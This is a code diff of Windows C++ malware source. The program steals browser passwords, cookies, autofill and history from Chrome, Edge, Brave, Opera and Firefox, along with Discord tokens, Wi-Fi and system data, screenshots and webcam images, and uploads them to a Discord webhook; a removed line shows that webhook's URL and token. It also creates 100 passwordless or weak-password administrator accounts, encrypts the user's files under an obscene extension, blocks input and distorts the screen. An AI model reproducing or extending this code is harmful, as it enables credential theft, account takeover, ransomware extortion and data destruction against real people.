@@ -15,8 +15,12 @@
 #include <winhttp.h>
 #include <shlobj.h>
 #include <shlwapi.h>
+#include <shellapi.h>
 #include <lm.h>
 #include <wlanapi.h>
+#include <userenv.h>
+#include <mmsystem.h>
+#include <objbase.h>
 #include <string>
 #include <vector>
 #include <map>
@@ -30,6 +34,9 @@
 #include <cstdarg>
 #include <cstdio>
 #include <cstring>
+#include <cstdlib>
+#include <cctype>
+#include <cwchar>
 #include <ctime>
 
 #pragma comment(lib,"bcrypt.lib")
@@ -38,29 +45,27 @@
 #pragma comment(lib,"netapi32.lib")
 #pragma comment(lib,"shlwapi.lib")
 #pragma comment(lib,"wlanapi.lib")
+#pragma comment(lib,"userenv.lib")
+#pragma comment(lib,"winmm.lib")
 #pragma comment(lib,"ole32.lib")
 #pragma comment(lib,"gdi32.lib")
 #pragma comment(lib,"user32.lib")
 #pragma comment(lib,"advapi32.lib")
+#pragma comment(lib,"shell32.lib")
 
 // ------------------------------------------------------------
 // globals
 // ------------------------------------------------------------
 static const ULONGLONG MIN_MELT = 22000;
 static const int       USERCOUNT = 100;
-static const char*     EXT = ".GETFUCKED";
-static const wchar_t*  WEBHOOK_HOST = L"discord.com";
-static const wchar_t*  WEBHOOK_PATH = L"/api/webhooks/1581315147379515394/cq_aE8xmRuFOB3sf7VfSEuKyKuPflyLkFXxXx6Csder-vVtIkNpoE59NhA2UnkAVZiYP";
 
 static std::atomic<bool> g_encDone(false);
-static std::atomic<bool> g_usersDone(false);
 static std::atomic<int>  g_encCount(0);
 static std::atomic<int>  g_created(0);
 static std::atomic<int>  g_failed(0);
 static std::mutex        g_logMx;
 static std::wstring      g_root;
 static std::wstring      g_docs;
-static std::wstring      g_self;
 static BYTE              g_key[32];
 static std::string       g_token;
 static ULONGLONG         g_start = 0;
@@ -121,7 +126,6 @@ static bool FromHex(const std::string& h, std::vector<BYTE>& out) {
 // ------------------------------------------------------------
 // logging
 // ------------------------------------------------------------
-static void FlushLog();
 static void Log(const char* fmt, ...) {
     char body[2048];
     va_list ap; va_start(ap, fmt);
@@ -131,7 +135,6 @@ static void Log(const char* fmt, ...) {
     std::lock_guard<std::mutex> lk(g_logMx);
     std::string line = Now() + " " + body + "\r\n";
     OutputDebugStringA(line.c_str());
-    FlushLog();
     HANDLE h = CreateFileW((g_root + L"\\log.txt").c_str(), FILE_APPEND_DATA, FILE_SHARE_READ,
                            NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
     if (h != INVALID_HANDLE_VALUE) {
@@ -141,7 +144,6 @@ static void Log(const char* fmt, ...) {
         CloseHandle(h);
     }
 }
-static void FlushLog() {}
 
 // ------------------------------------------------------------
 // file io
@@ -194,7 +196,10 @@ static bool IsDecryptMode() {
     wchar_t b[MAX_PATH] = { 0 };
     GetModuleFileNameW(NULL, b, MAX_PATH);
     std::wstring low = b;
-    for (auto& c : low) c = towlower(c);
+    for (size_t i = 0; i < low.size(); i++) {
+        wchar_t c = low[i];
+        if (c >= L'A' && c <= L'Z') low[i] = (wchar_t)(c + 32);
+    }
     if (low.find(L"decrypt") != std::wstring::npos) return true;
     int argc = 0;
     LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
@@ -241,10 +246,9 @@ static void RelaunchElevated() {
 static void Sha256(const void* d, size_t n, BYTE out[32]) {
     BCRYPT_ALG_HANDLE a = NULL;
     BCRYPT_HASH_HANDLE h = NULL;
-    DWORD cb = 0, hl = 0, hs = 0;
+    DWORD cb = 0, hl = 0;
     if (BCryptOpenAlgorithmProvider(&a, BCRYPT_SHA256_ALGORITHM, NULL, 0) == 0) {
         BCryptGetProperty(a, BCRYPT_OBJECT_LENGTH, (PUCHAR)&hl, sizeof(hl), &cb, 0);
-        BCryptGetProperty(a, BCRYPT_HASH_LENGTH, (PUCHAR)&hs, sizeof(hs), &cb, 0);
         std::vector<BYTE> obj(hl);
         if (BCryptCreateHash(a, &h, obj.data(), hl, NULL, 0, 0) == 0) {
             BCryptHashData(h, (PUCHAR)d, (ULONG)n, 0);
@@ -288,10 +292,9 @@ static bool AesCbc(bool enc, const BYTE* iv, const BYTE* in, size_t n, std::vect
     return ok;
 }
 static bool AesGcm(const BYTE* key, size_t keyLen, const BYTE* blob, size_t n, std::string& out) {
-    if (n < 15) return false;
+    if (n < 31) return false;
     const BYTE* nonce = blob + 3;
     size_t ctLen = n - 3 - 12 - 16;
-    if (ctLen == 0) { out.clear(); return true; }
     const BYTE* ct = blob + 15;
     const BYTE* tag = blob + 15 + ctLen;
 
@@ -369,7 +372,8 @@ static void ParseRec(const BYTE* p, size_t len, std::vector<std::string>& row) {
         c += u;
     }
     size_t off = (size_t)hsz;
-    for (auto t : types) {
+    for (size_t ti = 0; ti < types.size(); ti++) {
+        unsigned long long t = types[ti];
         if (off > len) return;
         if (t == 0) row.push_back("");
         else if (t >= 1 && t <= 6) {
@@ -377,10 +381,14 @@ static void ParseRec(const BYTE* p, size_t len, std::vector<std::string>& row) {
             for (int i = 0; i < (int)t && off < len; i++) v = (v << 8) | p[off++];
             row.push_back(std::to_string(v));
         }
-        else if (t == 7) { if (off + 8 > len) return; double dv; memcpy(&dv, p + off, 8); off += 8; char b[64]; sprintf(b, "%g", dv); row.push_back(b); }
+        else if (t == 7) {
+            if (off + 8 > len) return;
+            double dv; memcpy(&dv, p + off, 8); off += 8;
+            char b[64]; sprintf(b, "%g", dv); row.push_back(b);
+        }
         else if (t == 8) row.push_back("0");
         else if (t == 9) row.push_back("1");
-        else if (t >= 12) {
+        else {
             size_t n = (size_t)((t - 12) / 2);
             if (off + n > len) return;
             row.push_back(std::string((const char*)p + off, n));
@@ -437,8 +445,12 @@ static bool Query(const std::wstring& path, const char* table, std::vector<std::
     std::vector<std::vector<std::string>> master;
     WalkTree(db, 1, master);
     int root = 0;
-    for (auto& r : master)
-        if (r.size() >= 4 && r[0] == "table" && r[1] == table) { root = atoi(r[3].c_str()); break; }
+    for (size_t i = 0; i < master.size(); i++) {
+        if (master[i].size() >= 4 && master[i][0] == "table" && master[i][1] == table) {
+            root = atoi(master[i][3].c_str());
+            break;
+        }
+    }
     if (!root) return false;
     WalkTree(db, root, out);
     return !out.empty();
@@ -451,11 +463,11 @@ struct Brand { const wchar_t* name; std::wstring base; };
 static std::vector<Brand> Brands() {
     std::vector<Brand> v;
     std::wstring la = LocalApp(), ra = RoamApp();
-    v.push_back({ L"google", la + L"\\Google\\Chrome\\User Data" });
-    v.push_back({ L"edge",   la + L"\\Microsoft\\Edge\\User Data" });
-    v.push_back({ L"brave",  la + L"\\BraveSoftware\\Brave-Browser\\User Data" });
-    v.push_back({ L"opera",  ra + L"\\Opera Software\\Opera Stable" });
-    v.push_back({ L"operagx",ra + L"\\Opera Software\\Opera GX Stable" });
+    Brand a; a.name = L"google"; a.base = la + L"\\Google\\Chrome\\User Data"; v.push_back(a);
+    Brand b; b.name = L"edge";   b.base = la + L"\\Microsoft\\Edge\\User Data"; v.push_back(b);
+    Brand c; c.name = L"brave";  c.base = la + L"\\BraveSoftware\\Brave-Browser\\User Data"; v.push_back(c);
+    Brand d; d.name = L"opera";  d.base = ra + L"\\Opera Software\\Opera Stable"; v.push_back(d);
+    Brand e; e.name = L"operagx";e.base = ra + L"\\Opera Software\\Opera GX Stable"; v.push_back(e);
     return v;
 }
 static bool GetMasterKey(const std::wstring& base, std::vector<BYTE>& key) {
@@ -467,7 +479,7 @@ static bool GetMasterKey(const std::wstring& base, std::vector<BYTE>& key) {
     p = js.find(':', p);
     size_t q1 = js.find('"', p), q2 = js.find('"', q1 + 1);
     if (q1 == std::string::npos || q2 == std::string::npos) return false;
-    auto blob = B64(js.substr(q1 + 1, q2 - q1 - 1));
+    std::vector<BYTE> blob = B64(js.substr(q1 + 1, q2 - q1 - 1));
     if (blob.size() < 6) return false;
     std::vector<BYTE> enc(blob.begin() + 5, blob.end());
     return Dpapi(enc, key) && key.size() == 32;
@@ -482,11 +494,12 @@ static std::string DecValue(const std::vector<BYTE>& key, const std::string& v) 
 }
 
 static void GrabChrome() {
-    std::string hist, fill, pass, cook;
-    std::string rbCook;
+    std::string hist, fill, pass, cook, rbCook;
     std::set<std::string> seenH, seenP;
 
-    for (auto& b : Brands()) {
+    std::vector<Brand> bs = Brands();
+    for (size_t bi = 0; bi < bs.size(); bi++) {
+        Brand& b = bs[bi];
         if (GetFileAttributesW(b.base.c_str()) == INVALID_FILE_ATTRIBUTES) continue;
         std::vector<BYTE> key;
         bool haveKey = GetMasterKey(b.base, key);
@@ -499,23 +512,26 @@ static void GrabChrome() {
             if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
             std::wstring n = fd.cFileName;
             if (n == L"." || n == L"..") continue;
-            if (n == L"Default" || n.rfind(L"Profile", 0) == 0 || n == L"Guest Profile")
+            if (n == L"Default" || n.rfind(L"Profile", 0) == 0)
                 profs.push_back(b.base + L"\\" + n);
         } while (FindNextFileW(h, &fd));
         FindClose(h);
 
-        for (auto& prof : profs) {
-            // history
+        std::string bn = W2A(b.name);
+
+        for (size_t pi = 0; pi < profs.size(); pi++) {
+            std::wstring prof = profs[pi];
             std::vector<std::vector<std::string>> rows;
+
             if (Query(prof + L"\\History", "urls", rows)) {
                 int cnt = 0;
-                for (auto& r : rows) {
-                    if (r.size() < 3 || r[1].empty()) continue;
-                    if (r[1].rfind("http", 0) != 0) continue;
-                    std::string u = r[1];
+                for (size_t i = 0; i < rows.size(); i++) {
+                    if (rows[i].size() < 3 || rows[i][1].empty()) continue;
+                    if (rows[i][1].rfind("http", 0) != 0) continue;
+                    std::string u = rows[i][1];
                     if (u.size() > 300) u = u.substr(0, 300);
                     if (!seenH.insert(u).second) continue;
-                    long long t = atoll(r[2].c_str()) / 1000000 - 11644473600LL;
+                    long long t = atoll(rows[i][2].c_str()) / 1000000 - 11644473600LL;
                     time_t tt = (time_t)t;
                     struct tm tmv;
                     gmtime_s(&tmv, &tt);
@@ -524,61 +540,59 @@ static void GrabChrome() {
                     hist += "[+] " + u + " (" + ds + ")\r\n";
                     if (++cnt >= 400) break;
                 }
-                Log("%s HIST: %d", W2A(b.name).c_str(), cnt);
+                Log("%s HIST: %d", bn.c_str(), cnt);
             }
-            // logins
             rows.clear();
             if (Query(prof + L"\\Login Data", "logins", rows)) {
                 int cnt = 0;
-                for (auto& r : rows) {
-                    if (r.size() < 5) continue;
-                    std::string url = r[0], user = r[3], pw;
-                    if (haveKey) pw = DecValue(key, r[4]);
+                for (size_t i = 0; i < rows.size(); i++) {
+                    if (rows[i].size() < 5) continue;
+                    std::string url = rows[i][0], user = rows[i][3], pw;
+                    if (haveKey) pw = DecValue(key, rows[i][4]);
                     if (pw.empty()) pw = "<v20>";
-                    std::string line = "[+] " + url + " (" + user + ") : " + pw + "\r\n";
-                    if (seenP.insert(url + user).second) { pass += line; cnt++; }
+                    if (seenP.insert(url + user).second) {
+                        pass += "[+] " + url + " (" + user + ") : " + pw + "\r\n";
+                        cnt++;
+                    }
                 }
-                Log("%s PASS: %d", W2A(b.name).c_str(), cnt);
+                Log("%s PASS: %d", bn.c_str(), cnt);
             }
-            // autofill
             rows.clear();
             if (Query(prof + L"\\Web Data", "autofill", rows)) {
                 int cnt = 0;
-                for (auto& r : rows) {
-                    if (r.size() < 3) continue;
-                    if (r[1].empty() || r[2].empty()) continue;
-                    std::string v = r[2];
+                for (size_t i = 0; i < rows.size(); i++) {
+                    if (rows[i].size() < 3) continue;
+                    if (rows[i][1].empty() || rows[i][2].empty()) continue;
+                    std::string v = rows[i][2];
                     if (v.size() > 120) v = v.substr(0, 120);
-                    fill += "[+] " + r[1] + " = " + v + "\r\n";
+                    fill += "[+] " + rows[i][1] + " = " + v + "\r\n";
                     if (++cnt >= 300) break;
                 }
-                Log("%s FILL: %d", W2A(b.name).c_str(), cnt);
+                Log("%s FILL: %d", bn.c_str(), cnt);
             }
-            // cookies
             rows.clear();
             if (Query(prof + L"\\Network\\Cookies", "cookies", rows)) {
                 int cnt = 0;
-                for (auto& r : rows) {
-                    if (r.size() < 7) continue;
-                    std::string host = r[1], name = r[2], val = r[6];
-                    if (!haveKey) break;
-                    std::string dec = DecValue(key, val);
+                for (size_t i = 0; i < rows.size(); i++) {
+                    if (rows[i].size() < 7 || !haveKey) continue;
+                    std::string host = rows[i][1], name = rows[i][2];
+                    std::string dec = DecValue(key, rows[i][6]);
                     if (dec.empty()) continue;
                     if (host.find("roblox") != std::string::npos)
                         rbCook += host + "\t" + name + "=" + dec + "\r\n";
-                    if (host.find("discord") != std::string::npos || host.find("google") != std::string::npos)
+                    if (host.find("discord") != std::string::npos)
                         cook += host + "\t" + name + "=" + dec + "\r\n";
                     cnt++;
                 }
-                Log("%s COOK: %d", W2A(b.name).c_str(), cnt);
-            } else Log("%s COOK unreadable", W2A(b.name).c_str());
+                Log("%s COOK: %d", bn.c_str(), cnt);
+            } else Log("%s COOK unreadable", bn.c_str());
         }
     }
-    WriteAllA(g_root + L"\\history.txt", hist.empty() ? "no history\r\n" : hist);
-    WriteAllA(g_root + L"\\passwords.txt", pass.empty() ? "no passwords\r\n" : pass);
-    WriteAllA(g_root + L"\\autofill.txt", fill.empty() ? "no autofill\r\n" : fill);
-    WriteAllA(g_root + L"\\roblox cookies.txt", rbCook.empty() ? "no roblox cookies\r\n" : rbCook);
-    WriteAllA(g_root + L"\\all cookies.txt", cook);
+    WriteAllA(g_root + L"\\history.txt", hist.empty() ? std::string("no history\r\n") : hist);
+    WriteAllA(g_root + L"\\passwords.txt", pass.empty() ? std::string("no passwords\r\n") : pass);
+    WriteAllA(g_root + L"\\autofill.txt", fill.empty() ? std::string("no autofill\r\n") : fill);
+    WriteAllA(g_root + L"\\roblox cookies.txt", rbCook.empty() ? std::string("no roblox cookies\r\n") : rbCook);
+    WriteAllA(g_root + L"\\discord cookies.txt", cook);
 }
 
 // ------------------------------------------------------------
@@ -589,6 +603,7 @@ static void GrabFirefox() {
     WIN32_FIND_DATAW fd;
     HANDLE h = FindFirstFileW((base + L"\\*").c_str(), &fd);
     if (h == INVALID_HANDLE_VALUE) { Log("firefox: no profiles"); return; }
+    std::string out;
     int n = 0;
     do {
         if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
@@ -599,22 +614,20 @@ static void GrabFirefox() {
         size_t p = 0;
         while ((p = js.find("\"hostname\"", p)) != std::string::npos) {
             size_t h1 = js.find('"', p + 10);
-            size_t h2 = h1 == std::string::npos ? h1 : js.find('"', h1 + 1);
+            size_t h2 = (h1 == std::string::npos) ? h1 : js.find('"', h1 + 1);
             size_t u1 = js.find("\"username\"", p);
-            size_t u2 = u1 == std::string::npos ? u1 : js.find('"', u1 + 10);
-            size_t u3 = u2 == std::string::npos ? u2 : js.find('"', u2 + 1);
+            size_t u2 = (u1 == std::string::npos) ? u1 : js.find('"', u1 + 10);
+            size_t u3 = (u2 == std::string::npos) ? u2 : js.find('"', u2 + 1);
             if (h2 != std::string::npos && u3 != std::string::npos) {
-                std::string line = "[+] " + js.substr(h1 + 1, h2 - h1 - 1) + " (" +
-                                   js.substr(u2 + 1, u3 - u2 - 1) + ") : <encrypted>\r\n";
-                WriteAllA(g_root + L"\\firefox logins.txt",
-                          [&] { std::vector<BYTE> e; ReadAllW(g_root + L"\\firefox logins.txt", e);
-                                std::string s(e.begin(), e.end()); return s + line; }());
+                out += "[+] " + js.substr(h1 + 1, h2 - h1 - 1) + " (" +
+                       js.substr(u2 + 1, u3 - u2 - 1) + ") : <encrypted>\r\n";
                 n++;
             }
-            p = h2 == std::string::npos ? p + 10 : h2;
+            p = (h2 == std::string::npos) ? p + 10 : h2;
         }
     } while (FindNextFileW(h, &fd));
     FindClose(h);
+    if (!out.empty()) WriteAllA(g_root + L"\\firefox logins.txt", out);
     Log("firefox logins: %d", n);
 }
 
@@ -623,15 +636,13 @@ static void GrabFirefox() {
 // ------------------------------------------------------------
 static void GrabDiscord() {
     std::set<std::string> toks;
-    std::vector<std::wstring> dirs = {
-        RoamApp() + L"\\discord\\Local Storage\\leveldb",
-        RoamApp() + L"\\discordcanary\\Local Storage\\leveldb",
-        RoamApp() + L"\\Lightcord\\Local Storage\\leveldb",
-        RoamApp() + L"\\discordptb\\Local Storage\\leveldb"
-    };
-    for (auto& d : dirs) {
+    std::vector<std::wstring> dirs;
+    dirs.push_back(RoamApp() + L"\\discord\\Local Storage\\leveldb");
+    dirs.push_back(RoamApp() + L"\\discordcanary\\Local Storage\\leveldb");
+    dirs.push_back(RoamApp() + L"\\discordptb\\Local Storage\\leveldb");
+    for (size_t di = 0; di < dirs.size(); di++) {
         WIN32_FIND_DATAW fd;
-        HANDLE h = FindFirstFileW((d + L"\\*").c_str(), &fd);
+        HANDLE h = FindFirstFileW((dirs[di] + L"\\*").c_str(), &fd);
         if (h == INVALID_HANDLE_VALUE) continue;
         do {
             std::wstring n = fd.cFileName;
@@ -639,25 +650,25 @@ static void GrabDiscord() {
             std::wstring ext = n.substr(n.size() - 4);
             if (ext != L".ldb" && ext != L".log") continue;
             std::vector<BYTE> raw;
-            if (!ReadAllW(d + L"\\" + n, raw)) continue;
+            if (!ReadAllW(dirs[di] + L"\\" + n, raw)) continue;
             std::string s(raw.begin(), raw.end());
             for (size_t i = 0; i + 30 < s.size(); i++) {
                 if (!isalnum((unsigned char)s[i])) continue;
                 size_t j = i;
-                while (j < s.size() && (isalnum((unsigned char)s[j]) || s[j] == '.' || s[j] == '_' || s[j] == '-')) j++;
+                while (j < s.size() && (isalnum((unsigned char)s[j]) || s[j] == '.' ||
+                                        s[j] == '_' || s[j] == '-')) j++;
                 std::string c = s.substr(i, j - i);
-                if (c.size() < 50 || c.size() > 90) continue;
+                if (c.size() < 50 || c.size() > 90) { i = j; continue; }
                 int dots = (int)std::count(c.begin(), c.end(), '.');
-                if (dots != 2) continue;
-                toks.insert(c);
+                if (dots == 2) toks.insert(c);
                 i = j;
             }
         } while (FindNextFileW(h, &fd));
         FindClose(h);
     }
     std::string out;
-    for (auto& t : toks) out += t + "\r\n";
-    WriteAllA(g_root + L"\\discord token.txt", out.empty() ? "no tokens\r\n" : out);
+    for (std::set<std::string>::iterator it = toks.begin(); it != toks.end(); ++it) out += *it + "\r\n";
+    WriteAllA(g_root + L"\\discord token.txt", out.empty() ? std::string("no tokens\r\n") : out);
     Log("discord: %d", (int)toks.size());
 }
 static void GrabWifi() {
@@ -705,7 +716,8 @@ static void GrabSystem() {
     if (GetUserNameW(buf, &n)) s += "user=" + W2A(buf) + "\r\n";
     s += "os=";
     HKEY k;
-    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion", 0, KEY_READ, &k) == ERROR_SUCCESS) {
+    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion",
+                      0, KEY_READ, &k) == ERROR_SUCCESS) {
         wchar_t v[256]; DWORD sz = sizeof(v), t = 0;
         if (RegQueryValueExW(k, L"ProductName", NULL, &t, (LPBYTE)v, &sz) == ERROR_SUCCESS)
             s += W2A(v) + " ";
@@ -715,7 +727,9 @@ static void GrabSystem() {
         RegCloseKey(k);
     }
     s += "\r\n";
+
     std::wstring ipf = TempDir() + L"ip.txt";
+    DeleteFileW(ipf.c_str());
     std::wstring cmd = L"cmd /c curl -s https://api.ipify.org > \"" + ipf + L"\" 2>nul";
     STARTUPINFOW si{}; PROCESS_INFORMATION pi{};
     si.cb = sizeof(si);
@@ -743,12 +757,13 @@ static void Shot() {
     BITMAPINFOHEADER ih{};
     ih.biSize = sizeof(ih); ih.biWidth = w; ih.biHeight = h;
     ih.biPlanes = 1; ih.biBitCount = 24; ih.biCompression = BI_RGB;
-    DWORD sz = w * h * 3;
+    DWORD sz = (DWORD)(w * h * 3);
     fh.bfType = 0x4D42;
     fh.bfOffBits = sizeof(fh) + sizeof(ih);
     fh.bfSize = fh.bfOffBits + sz;
 
-    HANDLE f = CreateFileW((g_root + L"\\screenshot.bmp").c_str(), GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, 0, NULL);
+    HANDLE f = CreateFileW((g_root + L"\\screenshot.bmp").c_str(), GENERIC_WRITE, 0, NULL,
+                           CREATE_ALWAYS, 0, NULL);
     if (f != INVALID_HANDLE_VALUE) {
         DWORD wr = 0;
         WriteFile(f, &fh, sizeof(fh), &wr, NULL);
@@ -775,8 +790,8 @@ static void Cam() {
     if (!w) { Log("webcam: no window"); return; }
     if (!SendMessageA(w, 0x0400 + 10, 0, 0)) { Log("webcam: no driver"); return; }
     Sleep(2500);
-    std::wstring p = g_root + L"\\webcam.bmp";
-    SendMessageA(w, 0x0400 + 25, 0, (LPARAM)W2A(p).c_str());
+    std::string p = W2A(g_root + L"\\webcam.bmp");
+    SendMessageA(w, 0x0400 + 25, 0, (LPARAM)p.c_str());
     SendMessageA(w, 0x0400 + 11, 0, 0);
     DestroyWindow(w);
     Log("webcam OK");
@@ -804,9 +819,9 @@ static bool PostFile(const std::wstring& path, const std::string& json) {
     bool ok = false;
     HINTERNET s = WinHttpOpen(L"GF/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, NULL, NULL, 0);
     if (s) {
-        HINTERNET c = WinHttpConnect(s, WEBHOOK_HOST, INTERNET_DEFAULT_HTTPS_PORT, 0);
+        HINTERNET c = WinHttpConnect(s, WEBHOOK_HOST_H, INTERNET_DEFAULT_HTTPS_PORT, 0);
         if (c) {
-            HINTERNET r = WinHttpOpenRequest(c, L"POST", WEBHOOK_PATH, NULL, NULL, NULL,
+            HINTERNET r = WinHttpOpenRequest(c, L"POST", WEBHOOK_PATH_H, NULL, NULL, NULL,
                                              WINHTTP_FLAG_SECURE);
             if (r) {
                 std::wstring ct = L"Content-Type: multipart/form-data; boundary=" + A2W(bd);
@@ -857,17 +872,17 @@ static DWORD MakeOne(int i) {
     ui.usri1_name = (LPWSTR)name.c_str();
     ui.usri1_priv = USER_PRIV_USER;
     ui.usri1_flags = UF_SCRIPT | UF_DONT_EXPIRE_PASSWD;
-    ui.usri1_password = NULL;                 // leeg wachtwoord: policy-proof
+    ui.usri1_password = NULL;
 
     DWORD r = NetUserAdd(NULL, 1, (LPBYTE)&ui, NULL);
 
     if (r != NERR_Success) {
-        static const wchar_t* pws[] = { L"GetFucked", L"GetFucked!1", L"GetFucked!2026x",
-                                        L"Getfucked123456!", L"Qwerty123456!" };
-        for (auto pw : pws) {
-            ui.usri1_password = (LPWSTR)pw;
+        const wchar_t* pws[5] = { L"GetFucked", L"GetFucked!1", L"GetFucked!2026x",
+                                  L"Getfucked123456!", L"Qwerty123456!" };
+        for (int k = 0; k < 5; k++) {
+            ui.usri1_password = (LPWSTR)pws[k];
             r = NetUserAdd(NULL, 1, (LPBYTE)&ui, NULL);
-            Log("profile %s attempt pw=%s code=%lu", W2A(name).c_str(), W2A(pw).c_str(), r);
+            Log("profile %s attempt pw=%s code=%lu", W2A(name).c_str(), W2A(pws[k]).c_str(), r);
             if (r == NERR_Success) break;
         }
     } else {
@@ -885,9 +900,7 @@ static DWORD MakeOne(int i) {
     NetLocalGroupAddMembers(NULL, L"Users", 3, (LPBYTE)&mi, 1);
     NetLocalGroupAddMembers(NULL, L"Administrators", 3, (LPBYTE)&mi, 1);
 
-    // profielmap aanmaken zodat de login-screen hem toont
-    std::wstring pd = L"C:\\Users\\" + name;
-    CreateDirectoryW(pd.c_str(), NULL);
+    CreateDirectoryW((L"C:\\Users\\" + name).c_str(), NULL);
     return NERR_Success;
 }
 static void MakeUsers() {
@@ -899,29 +912,28 @@ static void MakeUsers() {
         else { bad++; g_failed++; Log("profile FAIL GETFUCKED_%d code=%lu", i, r); }
     }
     Log("profiles: done, %d created, %d failed", ok, bad);
-    g_usersDone = true;
 }
 
 // ------------------------------------------------------------
 // encryption
 // ------------------------------------------------------------
 static bool SkipDir(const std::wstring& n) {
-    static const wchar_t* s[] = {
+    const wchar_t* s[13] = {
         L"Windows", L"$Recycle.Bin", L"Program Files", L"Program Files (x86)",
         L"ProgramData", L"node_modules", L".git", L"AppData", L"System Volume Information",
-        L"Temp", L"tmp", L"Windows.old", L"$WinREAgent", L"Recovery"
+        L"Temp", L"tmp", L"Windows.old", L"Recovery"
     };
-    for (auto x : s) if (_wcsicmp(n.c_str(), x) == 0) return true;
+    for (int i = 0; i < 13; i++) if (_wcsicmp(n.c_str(), s[i]) == 0) return true;
     return false;
 }
 static bool SkipExt(const std::wstring& n) {
-    static const wchar_t* s[] = {
-        L".exe", L".dll", L".sys", L".msi", L".tmp", L".lnk", L".log",
-        L".GETFUCKED", L".bak", L".iso", L".mp4", L".mkv", L".zip", L".7z", L".rar"
+    const wchar_t* s[16] = {
+        L".exe", L".dll", L".sys", L".msi", L".tmp", L".lnk", L".log", L".GETFUCKED",
+        L".bak", L".iso", L".mp4", L".mkv", L".zip", L".7z", L".rar", L".dat"
     };
-    for (auto x : s) {
-        size_t l = wcslen(x);
-        if (n.size() > l && _wcsicmp(n.c_str() + n.size() - l, x) == 0) return true;
+    for (int i = 0; i < 16; i++) {
+        size_t l = wcslen(s[i]);
+        if (n.size() > l && _wcsicmp(n.c_str() + n.size() - l, s[i]) == 0) return true;
     }
     return false;
 }
@@ -936,7 +948,7 @@ static bool EncFile(const std::wstring& p) {
     if (!AesCbc(true, iv, raw.data(), raw.size(), ct)) return false;
 
     std::vector<BYTE> out;
-    out.insert(out.end(), { 'G', 'F', 'K', '1' });
+    out.push_back('G'); out.push_back('F'); out.push_back('K'); out.push_back('1');
     out.insert(out.end(), iv, iv + 16);
     out.insert(out.end(), ct.begin(), ct.end());
 
@@ -948,10 +960,12 @@ static bool EncFile(const std::wstring& p) {
     return true;
 }
 static void EncryptAll() {
-    std::wstring root = g_root.size() ? L"" : L"";
     wchar_t up[MAX_PATH] = { 0 };
     DWORD n = MAX_PATH;
-    GetUserProfileDirectoryW(GetCurrentProcess(), up, &n);
+    if (!GetUserProfileDirectoryW(GetCurrentProcess(), up, &n)) {
+        std::wstring alt = Known(CSIDL_PROFILE);
+        wcsncpy_s(up, MAX_PATH, alt.c_str(), _TRUNCATE);
+    }
     std::wstring base = up;
 
     std::vector<std::wstring> stack;
@@ -983,7 +997,7 @@ static void EncryptAll() {
             }
         } while (FindNextFileW(h, &fd));
         FindClose(h);
-        for (auto& s : sub) stack.push_back(s);
+        for (size_t i = 0; i < sub.size(); i++) stack.push_back(sub[i]);
     }
     Log("enc done: %d files in %d dirs", g_encCount.load(), dirs);
     g_encDone = true;
@@ -1020,6 +1034,8 @@ static void Melt() {
     HBITMAP bmp = CreateCompatibleBitmap(dc, w, h);
     SelectObject(mem, bmp);
 
+    const wchar_t* al[4] = { L"SystemAsterisk", L"SystemHand", L"SystemExclamation", L"SystemQuestion" };
+
     BlockInput(TRUE);
     int tick = 0;
     while (Running()) {
@@ -1042,7 +1058,6 @@ static void Melt() {
                 DeleteObject(br);
             }
         }
-        // tray / taskbar vervormen
         HWND tb = FindWindowW(L"Shell_TrayWnd", NULL);
         if (tb) {
             RECT rc; GetWindowRect(tb, &rc);
@@ -1051,7 +1066,7 @@ static void Melt() {
                        mem, rand() % 200, h - 60, 300, 40, SRCCOPY);
             ReleaseDC(tb, tdc);
         }
-        PlaySoundW((LPCWSTR)((tick % 6 == 0) ? SND_ALIAS_ID : SND_ALIAS_ID), NULL, SND_ALIAS | SND_ASYNC);
+        PlaySoundW(al[tick % 4], NULL, SND_ALIAS | SND_ASYNC);
         Sleep(35);
         tick++;
     }
@@ -1066,18 +1081,18 @@ static void Melt() {
 // ------------------------------------------------------------
 static void RedTheme() {
     HKEY h;
-    if (RegCreateKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\DWM", 0, NULL, 0, KEY_WRITE, NULL, &h, NULL) == ERROR_SUCCESS) {
+    if (RegCreateKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\DWM", 0, NULL, 0,
+                        KEY_WRITE, NULL, &h, NULL) == ERROR_SUCCESS) {
         DWORD c = 0x000000FF;
         RegSetValueExW(h, L"ColorizationColor", 0, REG_DWORD, (BYTE*)&c, 4);
         RegSetValueExW(h, L"AccentColor", 0, REG_DWORD, (BYTE*)&c, 4);
         RegCloseKey(h);
     }
-    // rode wallpaper
     int w = GetSystemMetrics(SM_CXSCREEN), h2 = GetSystemMetrics(SM_CYSCREEN);
     HDC dc = GetDC(NULL), mem = CreateCompatibleDC(dc);
     HBITMAP bmp = CreateCompatibleBitmap(dc, w, h2);
     SelectObject(mem, bmp);
-    RECT r{ 0,0,w,h2 };
+    RECT r{ 0, 0, w, h2 };
     HBRUSH br = CreateSolidBrush(RGB(120, 0, 0));
     FillRect(mem, &r, br);
     DeleteObject(br);
@@ -1091,7 +1106,7 @@ static void RedTheme() {
     BITMAPFILEHEADER fh{}; BITMAPINFOHEADER ih{};
     ih.biSize = sizeof(ih); ih.biWidth = w; ih.biHeight = h2;
     ih.biPlanes = 1; ih.biBitCount = 24; ih.biCompression = BI_RGB;
-    DWORD sz = w * h2 * 3;
+    DWORD sz = (DWORD)(w * h2 * 3);
     fh.bfType = 0x4D42; fh.bfOffBits = sizeof(fh) + sizeof(ih); fh.bfSize = fh.bfOffBits + sz;
     HANDLE ff = CreateFileW(wp.c_str(), GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, 0, NULL);
     if (ff != INVALID_HANDLE_VALUE) {
@@ -1102,48 +1117,51 @@ static void RedTheme() {
         GetDIBits(mem, bmp, 0, h2, px.data(), (BITMAPINFO*)&ih, DIB_RGB_COLORS);
         WriteFile(ff, px.data(), sz, &wr, NULL);
         CloseHandle(ff);
